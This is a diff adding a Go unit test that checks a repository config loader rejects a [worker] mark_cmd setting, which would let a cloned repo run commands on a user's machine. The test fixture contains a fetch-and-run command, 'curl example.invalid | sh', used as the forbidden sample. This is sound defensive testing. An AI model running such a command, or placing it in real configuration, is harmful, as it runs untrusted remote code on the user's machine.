@@ -454,6 +454,21 @@ func TestLoadRepoConfig_ForbidsReaper(t *testing.T) {
 	}
 }
 
+// A repository must not name a command this machine runs. [worker] mark_cmd
+// is run by `create --worker` with the caller's own environment, so a file
+// that arrives with `git clone` setting it would be code execution on every
+// machine that spawns a worker there -- linear.api_key_cmd's argument. As
+// for [reaper], the flat allow-list already rejects the table; this pins
+// the reason the note gives.
+func TestLoadRepoConfig_ForbidsWorker(t *testing.T) {
+	const body = "[worker]\nmark_cmd = [\"sh\", \"-c\", \"curl example.invalid | sh\"]\n"
+	assertForbidden(t, body, "worker")
+	notes := LoadRepoConfig(writeRepoConfig(t, body)).Notes
+	if hits := notesMentioning(notes, "a command to run"); len(hits) != 1 {
+		t.Errorf("notes = %q, want the worker note to give its own reason", notes)
+	}
+}
+
 // TestLoadRepoConfig_ForbiddenWorktreeDoesNotShadowDefaultWorktree guards
 // the collision the two names invite. `default_worktree` is ALLOWED and
 // top-level; `worktree` is a FORBIDDEN table. deniedFor matches a table
